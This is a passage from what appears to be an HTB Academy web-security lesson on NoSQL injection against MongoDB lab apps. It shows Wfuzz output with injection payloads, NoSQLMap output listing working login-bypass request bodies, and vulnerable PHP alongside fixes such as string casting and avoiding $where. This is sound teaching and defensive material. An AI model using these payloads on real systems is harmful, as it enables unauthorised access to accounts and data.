+000000007:   200        0 L      6 W        35 Ch       "', $or: [ {}, { 'a':'a"
+000000002:   200        0 L      6 W        35 Ch       ", $where: '1 == 1'"
+000000011:   200        0 L      6 W        35 Ch       "|| 1==1"
+000000013:   200        0 L      6 W        35 Ch       "' &amp;&amp; this.password.match(/.*/)//+%00"
+000000016:   200        0 L      6 W        35 Ch       "'%20%26%26%20this.passwordzz.match(/.*/)//+%00"
+000000019:   200        0 L      6 W        35 Ch       "[$ne]=1"
+000000020:   200        0 L      6 W        35 Ch       "';sleep(5000);"
+000000017:   200        0 L      6 W        35 Ch       "{$gt: ''}"
+000000018:   200        3 L      13 W       136 Ch      "{"$gt": ""}"
+000000015:   200        0 L      6 W        35 Ch       "'%20%26%26%20this.password.match(/.*/)//+%00"
+000000014:   200        0 L      6 W        35 Ch       "' &amp;&amp; this.passwordzz.match(/.*/)//+%00"
+000000022:   200        0 L      6 W        35 Ch       "{$nin: [""]}}"
+000000012:   200        0 L      6 W        35 Ch       "' || 'a'=='a"
+000000021:   200        0 L      6 W        35 Ch       "';it=new%20Date();do{pt=new%20Date();}while(pt-it&lt;5000);"
+
+Total time: 0.036365
+Processed Requests: 22
+Filtered Requests: 0
+Requests/sec.: 604.9728
+</code></pre></div><p>With the argument <code>-z</code>, we supplied the wordlist we will use (SecLists' in this case), with <code>-u</code> we supplied the URL of the target application, and then with <code>-d</code> we supplied POST data (the JSON object containing the tracking number in this case) that should be sent. Instead of a tracking number, we put <code>FUZZ</code> in the POST data, which Wfuzz will replace with payloads from our wordlist when fuzzing.</p>
+<p>Taking a look at the results, we can see that <code>{"$gt":""}</code> stands out because the response size was <code>136 Ch</code> compared to all other responses, which were <code>35 Ch</code> long. This implies that this specific payload caused the server to react differently, and we should follow this up by manually resending the payload and seeing the result.</p>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">Tools</h2>
+<h4>NoSQLMap</h4>
+<p><a href="https://github.com/codingo/NoSQLMap" target="_blank" rel="noopener noreferrer">NoSQLmap</a> is an open-source Python 2 tool for identifying NoSQL injection vulnerabilities. We can install it by running the following commands (the <a href="https://github.com/codingo/NoSQLMap/tree/master/docker" target="_blank" rel="noopener noreferrer">Docker</a> container does not seem to work).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/codingo/NoSQLMap.git
+cd NoSQLMap
+sudo apt install python2.7
+wget https://bootstrap.pypa.io/pip/2.7/get-pip.py
+python2 get-pip.py
+pip2 install couchdb
+pip2 install --upgrade setuptools
+pip2 install pbkdf2
+pip2 install pymongo
+pip2 install ipcalc
+</code></pre></div><p>We can demonstrate this tool on <code>MangoMail</code>. Imagine we know the admin's email is <code>admin@mangomail.com</code>, and we want to test if the <code>password</code> field is vulnerable to NoSQL injection. To test that out, we can run <code>NoSQLMap</code> with the following arguments:</p>
+<ul>
+<li><code>--attack 2</code> to specify a <code>Web attack</code></li>
+<li><code>--victim 127.0.0.1</code> to specify the IP address</li>
+<li><code>--webPort 80</code> to specify the port</li>
+<li><code>--uri /index.php</code> to specify the URL we want to send requests to</li>
+<li><code>--httpMethod POST</code> to specify we want to send POST requests</li>
+<li><code>--postData email,admin@mangomail.com,password,qwerty</code> to specify the two parameters <code>email</code> and <code>password</code> that we want to send with the default values <code>admin@mangomail.com</code> and <code>qwerty</code> respectively</li>
+<li><code>--injectedParameter 1</code> to specify we want to test the <code>password</code> parameter</li>
+<li><code>--injectSize 4</code> to specify a default size for randomly generated data</li>
+</ul>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python2 nosqlmap.py --attack 2 --victim 127.0.0.1 --webPort 80 --uri /index.php --httpMethod POST --postData 
+
+email,admin@mangomail.com,password,qwerty --injectedParameter 1 --injectSize 4
+Web App Attacks (POST)
+===============
+Checking to see if site at 127.0.0.1:80/index.php is up...
+App is up!
+List of parameters:
+1-password
+2-email
+Injecting the password parameter...
+Using hQPH@iST3.com for injection testing.
+
+Sending random parameter value...
+Got response length of 1250.
+No change in response size injecting a random parameter..
+
+Test 1: PHP/ExpressJS != associative array injection
+Successful injection!
+
+
+Test 2:  PHP/ExpressJS &gt; Undefined Injection
+Successful injection!
+Test 3: $where injection (string escape)
+Successful injection!
+
+
+Test 4: $where injection (integer escape)
+Successful injection!
+
+
+Test 5: $where injection string escape (single record)
+Successful injection!
+
+
+Test 6: $where injection integer escape (single record)
+Successful injection!
+
+
+Test 7: This != injection (string escape)
+Successful injection!
+
+
+Test 8:  This != injection (integer escape)
+Successful injection!
+
+
+
+
+Exploitable requests:
+{'email': 'admin@mangomail.com', 'password[$ne]': 'hQPH@iST3.com'}
+{'email': 'admin@mangomail.com', 'password[$gt]': ''}
+{'password': "a'; return db.a.find(); var dummy='!", 'email': 'admin@mangomail.com', 'password[$gt]': ''}
+{'password': '1; return db.a.find(); var dummy=1', 'email': 'admin@mangomail.com', 'password[$gt]': ''}
+{'password': "a'; return db.a.findOne(); var dummy='!", 'email': 'admin@mangomail.com', 'password[$gt]': ''}
+{'password': '1; return db.a.findOne(); var dummy=1', 'email': 'admin@mangomail.com', 'password[$gt]': ''}
+{'password': "a'; return this.a != 'hQPH@iST3.com'; var dummy='!", 'email': 'admin@mangomail.com', 'password[$gt]': ''}
+{'password': "1; return this.a != 'hQPH@iST3.com'; var dummy=1", 'email': 'admin@mangomail.com', 'password[$gt]': ''}
+
+
+Possibly vulnerable requests:
+
+
+
+Timing based attacks:
+String attack-Unsuccessful
+Integer attack-Unsuccessful
+</code></pre></div><p>The results show that the injection was successful with multiple requests, and we could carry on to check these out manually. As you may recall from a previous section, we just identified an authentication bypass!</p>
+<h4>Burp-NoSQLiScanner</h4>
+<p>There is an extension for Burp Suite <strong>Professional</strong>, which claims to scan for NoSQL injection vulnerabilities. I will not go more into depth because I can't assume every student has a Burp Suite Professional license. However, if you do have one, then perhaps you want to check this out (<a href="https://github.com/matrix/Burp-NoSQLiScanner" target="_blank" rel="noopener noreferrer">Link to Github</a>, <a href="https://portswigger.net/bappstore/605a859f0a814f0cbbdce92bc64233b4" target="_blank" rel="noopener noreferrer">Link to BAppStore</a>)</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Preventing NoSQL Injection Vulnerabilities<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-10-h2-1" class="anchored">Introduction</h2>
+<p>NoSQL injection vulnerabilities arise when user input is passed into a NoSQL query without being properly sanitized first. Let's walk through the four examples we covered in the last 'chapter' and explain what went wrong and how to fix them.</p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">String Casting with Input Validation</h2>
+<h4>MangoMail</h4>
+<p>In the case of <code>MangoMail</code>, this is what the vulnerable code looked like on the server side:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+    <span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">'REQUEST_METHOD'</span>] === <span class="hljs-string">"POST"</span>):
+        <span class="hljs-keyword">if</span> (!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"Missing `email` parameter"</span>);
+        <span class="hljs-keyword">if</span> (!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"Missing `password` parameter"</span>);
+        <span class="hljs-keyword">if</span> (<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"`email` can not be empty"</span>);
+        <span class="hljs-keyword">if</span> (<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"`password` can not be empty"</span>);
+
+        <span class="hljs-variable">$manager</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Manager</span>(<span class="hljs-string">"mongodb://127.0.0.1:27017"</span>);
+        <span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"email"</span> =&gt; <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>], <span class="hljs-string">"password"</span> =&gt; <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>]));
+        <span class="hljs-variable">$cursor</span> = <span class="hljs-variable">$manager</span>-&gt;<span class="hljs-title function_ invoke__">executeQuery</span>(<span class="hljs-string">'mangomail.users'</span>, <span class="hljs-variable">$query</span>);
+        
+        <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">count</span>(<span class="hljs-variable">$cursor</span>-&gt;<span class="hljs-title function_ invoke__">toArray</span>()) &gt; <span class="hljs-number">0</span>) {
+            ...
+</code></pre></div><p>We can see that the problem is <code>$_POST['email']</code> and <code>$_POST['password']</code> are passed directly into the query array without sanitization, leading to a <code>NoSQL injection</code> which we were able to exploit to <code>bypass authentication</code>.</p>
+<p>MongoDB is <a href="https://www.techtarget.com/whatis/definition/strongly-typed" target="_blank" rel="noopener noreferrer">strongly-typed</a>, meaning if you pass a string, MongoDB will interpret it as a string (<code>1 != "1"</code>). This is unlike PHP (7.4), which is <code>weakly-typed</code> and will evaluate <code>1 == "1"</code> as <code>true</code>. Since both <code>email</code> and <code>password</code> are expected to be string values, we can cast the user input to strings to avoid anything arrays being passed.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"email"</span> =&gt; <span class="hljs-title function_ invoke__">strval</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>]), <span class="hljs-string">"password"</span> =&gt; <span class="hljs-title function_ invoke__">strval</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])));
+...
+</code></pre></div><p>Now queries like <code>email[$ne]=x</code> will be cast to <code>"Array"</code> and the attack will fail.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -a
+
+Interactive mode enabled
+
+php &gt; echo strval(array("op" =&gt; "val"));
+PHP Notice:  Array to string conversion in php shell code on line 1
+Array
+</code></pre></div><p>This by itself prevents the NoSQL injection attack from working; however, it would be a good idea to additionally verify that <code>email</code> matches the correct format (to avoid future vulnerabilities/errors). In <code>PHP</code> you can do that like this:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">filter_var</span>(<span class="hljs-variable">$email</span>, FILTER_VALIDATE_EMAIL)) {
+    <span class="hljs-comment">// Invalid email</span>
+    ...
+}
+<span class="hljs-comment">// Valid email</span>
+...
+</code></pre></div><h4>MangoPost</h4>
+<p>On the back end, <code>MangoPost</code> looks slightly different, but it is again the same problem and the same solution.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">'REQUEST_METHOD'</span>] === <span class="hljs-string">"POST"</span>) {
+    <span class="hljs-variable">$json</span> = <span class="hljs-title function_ invoke__">json_decode</span>(<span class="hljs-title function_ invoke__">file_get_contents</span>(<span class="hljs-string">'php://input'</span>));
+
+    <span class="hljs-variable">$manager</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Manager</span>(<span class="hljs-string">"mongodb://127.0.0.1:27017"</span>);
+    <span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"trackingNum"</span> =&gt; <span class="hljs-variable">$json</span>-&gt;trackingNum));
+    <span class="hljs-variable">$cursor</span> = <span class="hljs-variable">$manager</span>-&gt;<span class="hljs-title function_ invoke__">executeQuery</span>(<span class="hljs-string">'mangopost.tracking'</span>, <span class="hljs-variable">$query</span>);
+    <span class="hljs-variable">$res</span> = <span class="hljs-variable">$cursor</span>-&gt;<span class="hljs-title function_ invoke__">toArray</span>();
+    
+    <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">count</span>(<span class="hljs-variable">$res</span>) &gt; <span class="hljs-number">0</span>) {
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"Recipient:          "</span> . <span class="hljs-variable">$res</span>[<span class="hljs-number">0</span>]-&gt;recipient . <span class="hljs-string">"\n"</span>;
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"Address:            "</span> . <span class="hljs-variable">$res</span>[<span class="hljs-number">0</span>]-&gt;destination . <span class="hljs-string">"\n"</span>;
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"Mailed on:          "</span> . <span class="hljs-variable">$res</span>[<span class="hljs-number">0</span>]-&gt;mailedOn . <span class="hljs-string">"\n"</span>;
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"Estimated Delivery: "</span> . <span class="hljs-variable">$res</span>[<span class="hljs-number">0</span>]-&gt;eta;
+    } <span class="hljs-keyword">else</span> {
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"This tracking number does not exist"</span>;
+    }
+
+    <span class="hljs-keyword">die</span>();
+}
+...
+</code></pre></div><p>Cast to a string!</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"trackingNum"</span> =&gt; <span class="hljs-title function_ invoke__">strval</span>(<span class="hljs-variable">$json</span>-&gt;trackingNum)));
+...
+</code></pre></div><p>Tracking numbers most likely have a format they follow, so in addition to this cast, we should probably verify that. Let's imagine tracking numbers can contain upper/lowercase letters, digits, and curly braces (<code>/^[a-z0-9\{\}]+$/i</code>). We could create a RegEx to match this and verify tracking numbers like this:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">preg_match</span>(<span class="hljs-string">'/^[a-z0-9\{\}]+$/i'</span>, <span class="hljs-variable">$trackingNum</span>)) {
+    <span class="hljs-comment">// Invalid tracking number</span>
+    ...
+}
+<span class="hljs-comment">// Valid tracking number</span>
+...
+</code></pre></div><hr>
+<h2 id="section-10-h2-3" class="anchored">String Casting without Input Validation</h2>
+<h4>MangoSearch</h4>
+<p>The problem in <code>MangoSearch</code> is the same - the query parameter <code>$_GET['q']</code> is passed without sanitization into the query array, leading to <code>NoSQL injection</code>.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'q'</span>]) &amp;&amp; !<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'q'</span>])):
+    <span class="hljs-variable">$manager</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Manager</span>(<span class="hljs-string">"mongodb://127.0.0.1:27017"</span>);
+    <span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"name"</span> =&gt; <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'q'</span>]));
+    <span class="hljs-variable">$cursor</span> = <span class="hljs-variable">$manager</span>-&gt;<span class="hljs-title function_ invoke__">executeQuery</span>(<span class="hljs-string">'mangosearch.types'</span>, <span class="hljs-variable">$query</span>);
+    <span class="hljs-variable">$res</span> = <span class="hljs-variable">$cursor</span>-&gt;<span class="hljs-title function_ invoke__">toArray</span>();
+    <span class="hljs-keyword">foreach</span> (<span class="hljs-variable">$res</span> <span class="hljs-keyword">as</span> <span class="hljs-variable">$type</span>) {
+        ...
+</code></pre></div><p>Just like in <code>MangoMail</code>, the value of <code>name</code> is expected to be a <code>string</code>, so we can cast <code>$_GET['q']</code> to a string to prevent the <code>NoSQLi</code> vulnerability.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"name"</span> =&gt; <span class="hljs-title function_ invoke__">strval</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'q'</span>])));
+...
+</code></pre></div><hr>
+<h2 id="section-10-h2-4" class="anchored">Query Rewriting</h2>
+<h4>MangoOnline</h4>
+<p>Unlike the previous three examples, simply casting to a string will not work in the case of <code>MangoOnline</code> since the exploit did not involve any arrays. As a quick reminder, this is what the back-end code looks like:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">'REQUEST_METHOD'</span>] === <span class="hljs-string">"POST"</span>) {
+    <span class="hljs-variable">$q</span> = <span class="hljs-keyword">array</span>(<span class="hljs-string">'$where'</span> =&gt; <span class="hljs-string">'this.username === "'</span> . <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>] . <span class="hljs-string">'" &amp;&amp; this.password === "'</span> . <span class="hljs-title function_ invoke__">md5</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>]) . <span class="hljs-string">'"'</span>);
+
+    <span class="hljs-variable">$manager</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Manager</span>(<span class="hljs-string">"mongodb://127.0.0.1:27017"</span>);
+    <span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-variable">$q</span>);
+    <span class="hljs-variable">$cursor</span> = <span class="hljs-variable">$manager</span>-&gt;<span class="hljs-title function_ invoke__">executeQuery</span>(<span class="hljs-string">'mangoonline.users'</span>, <span class="hljs-variable">$query</span>);
+    <span class="hljs-variable">$res</span> = <span class="hljs-variable">$cursor</span>-&gt;<span class="hljs-title function_ invoke__">toArray</span>();
+    <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">count</span>(<span class="hljs-variable">$res</span>) &gt; <span class="hljs-number">0</span>) {
+        ...
+</code></pre></div><p>The best option, in this case, is to convert the MongoDB query into one that doesn't evaluate JavaScript while not introducing new vulnerabilities. In this case, it is quite simple:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">'REQUEST_METHOD'</span>] === <span class="hljs-string">"POST"</span>) {
+    <span class="hljs-variable">$manager</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Manager</span>(<span class="hljs-string">"mongodb://127.0.0.1:27017"</span>);
+    <span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">'username'</span> =&gt; <span class="hljs-title function_ invoke__">strval</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>]), <span class="hljs-string">'password'</span> =&gt; <span class="hljs-title function_ invoke__">md5</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])));
+...
+</code></pre></div><p>According to the <a href="https://www.mongodb.com/docs/manual/reference/operator/query/where/" target="_blank" rel="noopener noreferrer">developers</a> of MongoDB, you should only use <code>$where</code> if it is <code>impossible</code> to express a query any other way.</p>
+<p>If you don't use any queries which evaluate JavaScript in your project, then a good idea would be to completely <a href="https://www.mongodb.com/docs/manual/core/server-side-javascript/#std-label-disable-server-side-js" target="_blank" rel="noopener noreferrer">disable</a> server-side JavaScript evaluation, which is enabled by default.</p>
+<hr>
+<h2 id="section-10-h2-5" class="anchored">Conclusion</h2>
+<p>These steps patched the four vulnerable websites against <code>NoSQL injections</code>. Traditional SQL databases have parameterized queries which are an excellent way to prevent injection but preventing <code>MongoDB / NoSQL injection</code> is not as simple. The best you can do as a developer is:</p>
+<ol>
+<li>Never use raw user input. Always sanitize, for example, with a white list of acceptable values.</li>
+<li>Avoid using JavaScript expressions as much as possible. Most queries can be written with regular query operators.</li>
+</ol>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Skills Assessment I<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><code>MangoAPI</code> has contracted you to test their API for <code>NoSQL injection</code> vulnerabilities, specifically the login endpoint. The endpoint is documented as follows:</p>
+<p><strong><code>POST /api/login</code></strong></p>
+<ul>
+<li>Log in and receive a user's authorization token</li>
+<li>Request requires the parameters: <code>username</code> and <code>password</code></li>
+<li>Request accepts parameters in a <code>JSON</code> body</li>
+<li>Request requires the header <code>Content-Type: application/json</code></li>
+</ul>
+<p>For testing purposes, <code>MangoAPI</code> provisioned you an account with the credentials <code>pentest:pentest</code>.</p>
+<p>Use the skills learned in this module to assess the API for NoSQL injection flaws and submit the flag that you discover in the process.</p>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Skills Assessment II<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><code>MangoFile</code> have asked you to asses their <code>Secure Data Exchange</code> solution for vulnerabilities. You have not been provided any credentials for this assessment. The goal of this exercise is to gain authenticated access and submit the flag.</p>
+<p><img class="md-image" src="../../assets/media/b6/b6bab5f39a993fd3.webp" alt="Mango File login page with username and password fields, 'Log In' button, and 'Forgot your password?' link." width="1318" height="767" loading="lazy" decoding="async" data-full="../../assets/media/b6/b6bab5f39a993fd3.webp" data-caption="Mango File login page with username and password fields, 'Log In' button, and 'Forgot your password?' link."></p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">12 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to NoSQL</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Background</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Introduction to MongoDB</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Conclusion</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Introduction to NoSQL Injection</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">What is NoSQL Injection?</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Scenario (Node.JS)</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">Types of NoSQL Injection</a></li><li><a href="#section-2-h2-4" data-toc-link="section-2-h2-4">Moving On</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Bypassing Authentication</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">MangoMail</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Alternative Queries</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>In-Band Data Extraction</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Theory</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">MangoSearch</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Alternative Queries</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Blind Data Extraction</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">MangoPost</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Automating Blind Data Extraction</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Scenario</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Developing the Script</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">The finished script</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Server-Side JavaScript Injection</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Theory</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">MangoOnline</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Automating Server-Side JavaScript Injection</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Developing the Script</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Optimizing the Script</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">The finished script</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Tools of the Trade</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Fuzzing with Wordlists</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Tools</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Preventing NoSQL Injection Vulnerabilities</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Introduction</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">String Casting with Input Validation</a></li><li><a href="#section-10-h2-3" data-toc-link="section-10-h2-3">String Casting without Input Validation</a></li><li><a href="#section-10-h2-4" data-toc-link="section-10-h2-4">Query Rewriting</a></li><li><a href="#section-10-h2-5" data-toc-link="section-10-h2-5">Conclusion</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Skills Assessment I</span></a></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Skills Assessment II</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../introduction-to-deserialization-attacks/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Introduction to Deserialization Attacks</strong></a>
+  <a class="module-nav-link next" href="../introduction-to-penetration-testing/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Introduction to Penetration Testing</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
